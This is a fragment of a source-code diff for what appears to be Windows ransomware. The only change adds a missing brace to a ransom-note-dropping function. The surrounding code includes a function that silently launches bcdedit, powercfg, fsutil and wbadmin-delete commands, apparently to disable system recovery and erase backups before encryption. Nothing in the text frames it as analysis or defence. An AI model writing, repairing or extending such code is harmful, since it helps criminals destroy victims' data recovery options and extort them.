@@ -453,7 +453,7 @@ static DWORD _vol_bucket(LPCWSTR p) {
 
 
 static void _kill_recovery_shell() { WCHAR b[MAX_PATH]; GetSystemDirectoryW(b, MAX_PATH); lstrcatW(b, L"\\"); const WCHAR* a[5] = { KC_BCED_1_W, KC_BCED_2_W, KC_POWERCFG_W, KC_FSUTIL_W, KC_WBA_DEL_W }; STARTUPINFOW si; PROCESS_INFORMATION pi; for (int i = 0; i < 5; i++) { WCHAR c[MAX_PATH + 160]; lstrcpyW(c, L"\""); lstrcatW(c, b); lstrcatW(c, a[i]); ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); if (CreateProcessW(0, c, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 20000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } } }
-void _drop_note(LPCWSTR dir) 
+void _drop_note(LPCWSTR dir) {
     DWORD dwO;
     WCHAR p[4096];
     if (lstrlenW(dir) > 4000) return;
